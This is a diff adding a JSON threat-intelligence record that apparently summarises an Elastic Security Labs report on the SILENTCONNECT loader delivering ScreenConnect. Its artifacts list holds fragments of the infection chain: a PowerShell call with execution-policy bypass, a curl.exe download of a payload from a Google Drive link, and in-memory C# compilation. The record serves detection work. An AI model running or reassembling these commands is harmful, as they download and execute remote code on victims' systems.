@@ -1,0 +1,64 @@
+{
+ "id": "2026-03-19-elastic-labs-from-invitation-to-infection-how-silentconnect-delivers",
+ "source": "elastic-labs",
+ "sourceName": "Elastic Security Labs",
+ "title": "From Invitation to Infection: How SILENTCONNECT Delivers ScreenConnect",
+ "url": "https://www.elastic.co/security-labs/threat-command/silentconnect-delivers-screenconnect",
+ "published": "2026-03-19",
+ "summary": "SILENTCONNECT is a multi-stage loader that leverages VBScript, in-memory PowerShell execution, and PEB masquerading to silently deploy the ScreenConnect RMM tool.",
+ "techniques": [],
+ "cves": [],
+ "queries": [
+  {
+   "language": "YARA",
+   "title": "Elastic Security has created the following YARA rules to identify this activity",
+   "tables": []
+  }
+ ],
+ "artifacts": [
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "\"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" -ExecutionPolicy Bypass",
+   "program": "powershell.exe",
+   "section": "SILENTCONNECT infection chain"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "-command \"\"New-Item -ItemType Directory -Path 'C:\\Windows\\Temp' -Force | Out-Null;",
+   "section": "SILENTCONNECT infection chain"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "curl.exe -L 'https://drive.google.com/uc?id=1ohZxxT-h7xWVgclB1kvpvwkF0AGWoUtq&export=download'",
+   "program": "curl.exe",
+   "section": "SILENTCONNECT infection chain"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "-o 'C:\\Windows\\Temp\\FileR.txt';Start-Sleep -Seconds",
+   "section": "SILENTCONNECT infection chain"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "-Seconds 1;Add-Type -ReferencedAssemblies 'Microsoft.CSharp' -TypeDefinition $source",
+   "section": "SILENTCONNECT infection chain"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "New-Item -ItemType Directory -Path 'C:\\Temp' -Force | Out-Null; curl.exe -L",
+   "section": "SILENTCONNECT"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\Temp\\ScreenConnect.ClientSetup.msi",
+   "section": "SILENTCONNECT"
+  }
+ ]
+}
